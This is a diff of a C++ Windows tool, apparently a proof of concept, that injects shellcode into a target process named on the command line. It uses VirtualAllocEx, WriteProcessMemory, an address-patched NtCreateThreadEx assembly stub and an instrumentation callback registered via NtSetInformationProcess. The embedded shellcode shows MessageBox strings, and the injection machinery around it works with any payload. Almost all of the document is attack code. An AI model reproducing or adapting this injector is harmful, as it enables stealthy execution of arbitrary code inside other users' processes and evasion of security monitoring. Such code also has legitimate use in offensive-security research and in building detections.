@@ -3,101 +3,121 @@
 // the thread jumps and hijacks to run our function isnetad of returning to where it lefts off 
 // SOOO kernel hijacks the thread for us 
 
-#include <iostream>
-#include <Windows.h>
-#include <stdio.h>
-#include <winnt.h>
-#include <cstdint>
-
-#pragma comment(linker, "/INCLUDE:CallbackHandler")
-
-
-// resolve func and it sets info for the specific process
-// running process setting changing - classes changes settings
-typedef NTSTATUS(NTAPI* pfNtSetInformationProcess)( // our func for registering a callback
-	HANDLE ProcessHandle,
-	ULONG ProcessInformationClass,
-	PVOID ProcessInformation,
-	ULONG ProcessInformationLength
-);
-
-
-typedef struct _PROCESS_INSTRUMENTATION_CALLBACK_INFORMATION {
-	ULONG Version;
-	ULONG Reserved;
-	PVOID Callback;
-} PROCESS_INSTRUMENTATION_CALLBACK_INFORMATION, *PPROCESS_INFORMATION_CALLBACK_INFORMATION;
-
-
-extern "C" void InstrumentationBridge();
-extern "C" void CallbackHandler(uintptr_t retAddr, uintptr_t Status);
+#include "Header.h"
 
 // avoid infinite recursion, using local thread - payload and what asm calls
 thread_local bool CallBack_g = false;
 static bool g_ThreadExecuted = false;
 
-unsigned char buf[] =
-"\xfc\x48\x81\xe4\xf0\xff\xff\xff\xe8\xcc\x00\x00\x00\x41"
-"\x51\x41\x50\x52\x48\x31\xd2\x51\x56\x65\x48\x8b\x52\x60"
-"\x48\x8b\x52\x18\x48\x8b\x52\x20\x48\x8b\x72\x50\x41\xb9"
-"\xea\xe4\x42\x27\x48\x0f\xb7\x4a\x48\x48\x31\xc0\xac\x3c"
-"\x61\x7c\x02\x2c\x20\x41\xc1\xc9\x0d\x41\x01\xc1\xe2\xed"
-"\x52\x41\x51\x48\x8b\x52\x20\x8b\x42\x3c\x48\x01\xd0\x66"
-"\x81\x78\x18\x0b\x02\x0f\x85\x6f\x00\x00\x00\x8b\x80\x88"
-"\x00\x00\x00\x48\x85\xc0\x74\x64\x48\x01\xd0\x50\x44\x8b"
-"\x40\x20\x49\x01\xd0\x8b\x48\x18\xe3\x53\x48\xff\xc9\x44"
-"\x8b\x4c\x24\x08\x41\x8b\x34\x88\x48\x01\xd6\x48\x31\xc0"
-"\x41\xc1\xc9\x0d\xac\x41\x01\xc1\x38\xe0\x75\xf1\x45\x39"
-"\xd1\x75\xdb\x58\x44\x8b\x40\x24\x49\x01\xd0\x66\x41\x8b"
-"\x0c\x48\x44\x8b\x40\x1c\x49\x01\xd0\x41\x8b\x04\x88\x48"
-"\x01\xd0\x41\x58\x41\x58\x5e\x59\x5a\x41\x58\x41\x59\x41"
-"\x5a\x48\x83\xec\x20\x41\x52\xff\xe0\x58\x41\x59\x5a\x48"
-"\x8b\x12\xe9\x4b\xff\xff\xff\x5d\xe8\x0b\x00\x00\x00\x75"
-"\x73\x65\x72\x33\x32\x2e\x64\x6c\x6c\x00\x59\x41\xba\x45"
-"\xf8\xcd\xb5\xff\xd5\x49\xc7\xc1\x00\x00\x00\x00\xe8\x23"
-"\x00\x00\x00\x41\x72\x65\x20\x79\x6f\x75\x27\x72\x65\x20"
-"\x72\x65\x61\x64\x79\x20\x74\x6f\x20\x62\x65\x20\x75\x6e"
-"\x70\x6c\x75\x67\x67\x65\x64\x20\x3f\x00\x5a\xe8\x09\x00"
-"\x00\x00\x51\x55\x45\x53\x54\x49\x4f\x4e\x00\x41\x58\x48"
-"\x31\xc9\x41\xba\x8d\xef\x0c\x79\xff\xd5\xbb\x65\x61\x80"
-"\xc4\x41\xba\x2b\xd9\x13\x58\xff\xd5\x48\x83\xc4\x28\x3c"
-"\x06\x7c\x0a\x80\xfb\xe0\x75\x05\xbb\x06\xdd\x75\x76\x6a"
-"\x00\x59\x41\x89\xda\xff\xd5";
+unsigned char buf[] = {
+	0xfc,0x48,0x81,0xe4,0xf0,0xff,0xff,0xff,0xe8,0xcc,0x00,0x00,0x00,0x41
+	,0x51,0x41,0x50,0x52,0x48,0x31,0xd2,0x51,0x56,0x65,0x48,0x8b,0x52,0x60
+	,0x48,0x8b,0x52,0x18,0x48,0x8b,0x52,0x20,0x48,0x8b,0x72,0x50,0x41,0xb9
+	,0xea,0xe4,0x42,0x27,0x48,0x0f,0xb7,0x4a,0x48,0x48,0x31,0xc0,0xac,0x3c
+	,0x61,0x7c,0x02,0x2c,0x20,0x41,0xc1,0xc9,0x0d,0x41,0x01,0xc1,0xe2,0xed
+	,0x52,0x41,0x51,0x48,0x8b,0x52,0x20,0x8b,0x42,0x3c,0x48,0x01,0xd0,0x66
+	,0x81,0x78,0x18,0x0b,0x02,0x0f,0x85,0x6f,0x00,0x00,0x00,0x8b,0x80,0x88
+	,0x00,0x00,0x00,0x48,0x85,0xc0,0x74,0x64,0x48,0x01,0xd0,0x50,0x44,0x8b
+	,0x40,0x20,0x49,0x01,0xd0,0x8b,0x48,0x18,0xe3,0x53,0x48,0xff,0xc9,0x44
+	,0x8b,0x4c,0x24,0x08,0x41,0x8b,0x34,0x88,0x48,0x01,0xd6,0x48,0x31,0xc0
+	,0x41,0xc1,0xc9,0x0d,0xac,0x41,0x01,0xc1,0x38,0xe0,0x75,0xf1,0x45,0x39
+	,0xd1,0x75,0xdb,0x58,0x44,0x8b,0x40,0x24,0x49,0x01,0xd0,0x66,0x41,0x8b
+	,0x0c,0x48,0x44,0x8b,0x40,0x1c,0x49,0x01,0xd0,0x41,0x8b,0x04,0x88,0x48
+	,0x01,0xd0,0x41,0x58,0x41,0x58,0x5e,0x59,0x5a,0x41,0x58,0x41,0x59,0x41
+	,0x5a,0x48,0x83,0xec,0x20,0x41,0x52,0xff,0xe0,0x58,0x41,0x59,0x5a,0x48
+	,0x8b,0x12,0xe9,0x4b,0xff,0xff,0xff,0x5d,0xe8,0x0b,0x00,0x00,0x00,0x75
+	,0x73,0x65,0x72,0x33,0x32,0x2e,0x64,0x6c,0x6c,0x00,0x59,0x41,0xba,0x45
+	,0xf8,0xcd,0xb5,0xff,0xd5,0x49,0xc7,0xc1,0x00,0x00,0x00,0x00,0xe8,0x23
+	,0x00,0x00,0x00,0x41,0x72,0x65,0x20,0x79,0x6f,0x75,0x27,0x72,0x65,0x20
+	,0x72,0x65,0x61,0x64,0x79,0x20,0x74,0x6f,0x20,0x62,0x65,0x20,0x75,0x6e
+	,0x70,0x6c,0x75,0x67,0x67,0x65,0x64,0x20,0x3f,0x00,0x5a,0xe8,0x09,0x00
+	,0x00,0x00,0x51,0x55,0x45,0x53,0x54,0x49,0x4f,0x4e,0x00,0x41,0x58,0x48
+	,0x31,0xc9,0x41,0xba,0x8d,0xef,0x0c,0x79,0xff,0xd5,0xbb,0x65,0x61,0x80
+	,0xc4,0x41,0xba,0x2b,0xd9,0x13,0x58,0xff,0xd5,0x48,0x83,0xc4,0x28,0x3c
+	,0x06,0x7c,0x0a,0x80,0xfb,0xe0,0x75,0x05,0xbb,0x06,0xdd,0x75,0x76,0x6a
+	,0x00,0x59,0x41,0x89,0xda,0xff,0xd5
+};
+
+// compile the asm to obj file 
+unsigned char asm_NtcreateThreadEx[] = {
+	0x48, 0xBA, 0x11, 0x11, 0x11, 0x11, 0x11, 0x11, 0x11, 0x11, 0x80, 0x3A, 0x00, 0x74, 0x02, 0xEB, 0x5F, 0xC6, 0x02, 0x01, 0x9C, 0x50, 0x51, 0x52, 0x41, 0x50, 0x41, 0x51, 0x41, 0x52, 0x41, 0x53, 0x48, 0xB9, 0x44, 0x44, 0x44, 0x44, 0x44, 0x44, 0x44, 0x44, 0x48, 0x33, 0xD2, 0xBA, 0xFF, 0xFF, 0x1F, 0x00, 0x4D, 0x8B, 0xC0, 0x49, 0x83, 0xF1, 0xFF, 0x6A, 0x00, 0x6A, 0x00, 0x6A, 0x00, 0x6A, 0x00, 0x6A, 0x00, 0x6A, 0x00, 0x48, 0xB8, 0x22, 0x22, 0x22, 0x22, 0x22, 0x22, 0x22, 0x22, 0x50, 0x48, 0x83, 0xEC, 0x28, 0x48, 0x83, 0xEC, 0x28, 0x33, 0x33, 0x33, 0x33, 0xFF, 0xD0, 0x48, 0x83, 0xC4, 0x60, 0x41, 0x5B, 0x41, 0x5A, 0x41, 0x59, 0x41, 0x58, 0x5A, 0x59, 0x58, 0x9D, 0x41, 0xFF, 0xE2
+};
 
 
-extern "C" void CallbackHandler(uintptr_t retAddr, uintptr_t Status) {
 
-	if (CallBack_g == true) {
-		return;
-	}
-	// mark that we are handling the callback
-	CallBack_g = true;
-
-	
-	// only once
-	if (!g_ThreadExecuted) {
-		g_ThreadExecuted = true;
-
-		LPVOID pShellcode = VirtualAlloc(NULL, sizeof(buf), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
-		if (pShellcode) {
-			memcpy(pShellcode, buf, sizeof(buf));
-			((void(*)())pShellcode)();
-			printf("[+] payload returned successfully \n");
-		}
-	}
-
-	// resume back
-	CallBack_g = false;
-	return;
-
-}
-
-BOOL InstrumentationCallback() {
+BOOL InstrumentationCallback(LPCWSTR lpProcessName) {
 
 	NTSTATUS Status = NULL;
+	HANDLE hProcess = NULL;
+	DWORD pid = 0;
 
+	printf("[*] Opening Process %ls handle \n", lpProcessName);
+	if (!EnumProcess(lpProcessName, &hProcess)) {
+		printf("[!] EnumProcess Failed with %lu \n", GetLastError());
+		return FALSE;
+	}
+
+	pid = GetProcessId(hProcess);
+	printf("[+] PID FOUND !! [ %d ]\n", pid);
+	printf("[#] Press <Enter> to allocate remote address ...");
+	(void)getchar();
+
+	// ALLOCATIONS
+	LPVOID remoteFlag = VirtualAllocEx(hProcess, NULL, 1, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+	LPVOID remoteHandle = VirtualAllocEx(hProcess, NULL, sizeof(HANDLE), MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+	LPVOID remoteshellcode = VirtualAllocEx(hProcess, NULL, sizeof(buf), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+	LPVOID remoteAsm = VirtualAllocEx(hProcess, NULL, sizeof(asm_NtcreateThreadEx), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+
+	printf("[!] Allocating done for remote process ...\n");
+	printf("\t remote flag is at address [ 0x%p ] \n", remoteFlag);
+	printf("\t remote handle is at address [ 0x%p ] \n", remoteHandle);
+	printf("\t remote shellcode is at address [ 0x%p ] \n", remoteshellcode);
+	printf("\t remote ASM code is at address [ 0x%p ] \n", remoteAsm);
+	printf("[#] Press <Enter> to write process memory ...");
+	(void)getchar();
+
+	// write shellcode
+	WriteProcessMemory(hProcess, remoteshellcode, buf, sizeof(buf), NULL);
+
+	// resolve fun
 	HMODULE hNtdll = GetModuleHandleW(L"ntdll.dll");
-	pfNtSetInformationProcess NtSetInformationProcess = (pfNtSetInformationProcess)GetProcAddress(hNtdll, "NtSetInformationProcess");
+	LPVOID localNtCreateThreadEx = GetProcAddress(hNtdll, "NtCreateThreadEx");
+	DWORD_PTR offset = (DWORD_PTR)localNtCreateThreadEx - (DWORD_PTR)(hNtdll);
+
+
+	uint64_t ntdllBase = GetNtdllbase(L"ntdll.dll");
+	// calculate where the function lives inside notepad mem
+	// exmaple NTDLL NtCreateThreadEx will be loaded excalt 0xABC00 offset
+	uint64_t remoteCreatethreadEx = ntdllBase + offset;
+
+	// offsets for each pattern
+	int offset11 = findpattern(asm_NtcreateThreadEx, sizeof(asm_NtcreateThreadEx), 0x11);
+	int offset22 = findpattern(asm_NtcreateThreadEx, sizeof(asm_NtcreateThreadEx), 0x22);
+	int offset33 = findpattern(asm_NtcreateThreadEx, sizeof(asm_NtcreateThreadEx), 0x33); // func addr (3333333333333333h patch)
+	int offset44 = findpattern(asm_NtcreateThreadEx, sizeof(asm_NtcreateThreadEx), 0x44);
+
+	// check return value
+	if (offset11 == -1 || offset22 == -1 || offset33 == -1 || offset44 == -1) {
+		printf("[!] Unable to find pattern \n");
+		return FALSE;
+	}
+
+	// cast
+	uint64_t flagaddr = (uint64_t)remoteFlag;
+	uint64_t shellcodeaddr = (uint64_t)remoteshellcode;
+	uint64_t ntcreatethreadex_addr = remoteCreatethreadEx;
+	uint64_t handleaddr = (uint64_t)remoteHandle;
+
+	// copy :p and patch the actual addresses
+	memcpy(&asm_NtcreateThreadEx[offset11], &flagaddr, 8);
+	memcpy(&asm_NtcreateThreadEx[offset22], &shellcodeaddr, 8);
+	memcpy(&asm_NtcreateThreadEx[offset33], &ntcreatethreadex_addr, 8);
+	memcpy(&asm_NtcreateThreadEx[offset44], &handleaddr, 8);
+
+	// write full payload 
+	WriteProcessMemory(hProcess, remoteAsm, asm_NtcreateThreadEx, sizeof(asm_NtcreateThreadEx), NULL);
+
+	auto NtSetInformationProcess = reinterpret_cast<pfNtSetInformationProcess>(GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "NtSetInformationProcess"));
 	if (!NtSetInformationProcess) {
 		printf("[!] NtSetInformationProcess failed with error %d \n", GetLastError());
 		return FALSE;
@@ -107,8 +127,7 @@ BOOL InstrumentationCallback() {
 	PROCESS_INSTRUMENTATION_CALLBACK_INFORMATION hInfo = { 0 };
 	hInfo.Version = 0; // 0 for x64
 	hInfo.Reserved = 0;
-	hInfo.Callback = (PVOID)&InstrumentationBridge; // your registered callback - interceptor
-
+	hInfo.Callback = remoteAsm; // ur remote payload
 
 	// now setting for the thread that running
 	Status = NtSetInformationProcess(GetCurrentProcess(), 0x28, &hInfo, sizeof(hInfo));
@@ -117,6 +136,13 @@ BOOL InstrumentationCallback() {
 		return FALSE;
 	}
 
+	printf("[+] Callback Registered successfully \n");
+	printf("[#] Press <Enter> to run insteuemntation callback ...");
+	(void)getchar();
+	
+	Sleep(5000); // wait for notepad or idk ur target proc to make syscall
+
+	CloseHandle(hProcess);
 	return TRUE;
 }
 
@@ -164,29 +190,24 @@ BOOL Privileges() {
 
 
 
-int main() {
+int wmain(int argc, wchar_t* argv[]) {
+
+	if (argc != 2) {
+		printf("[!] Usage: ./ InstrumentationCallbackInjection <process.exe> \n");
+		return 0;
+	}
 
 	if (!Privileges()) {
 		printf("[!] You are Not admin \n");
 		return 1;
 	}
 
-	printf("[#] Press <Enter> to execute ...");
-	(void)getchar();
 
-	printf("[*] Bridge Address: 0x%p\n", (void*)&InstrumentationBridge);
-
-	if (!InstrumentationCallback()) {
+	
+	if (!InstrumentationCallback(argv[1])) {
 		printf("[!] InstrumentationCallback failed with error %d \n", GetLastError());
 		return FALSE;
 	}
-
-	printf("[+] callback registered successfully \n");
-	printf("[#] Press <Enter> to trigger callback ...\n");
-	(void)getchar();
-
-	Sleep(100);
-
 
 	// unregistered 
 	HMODULE hNtdll = GetModuleHandleW(L"ntdll.dll");
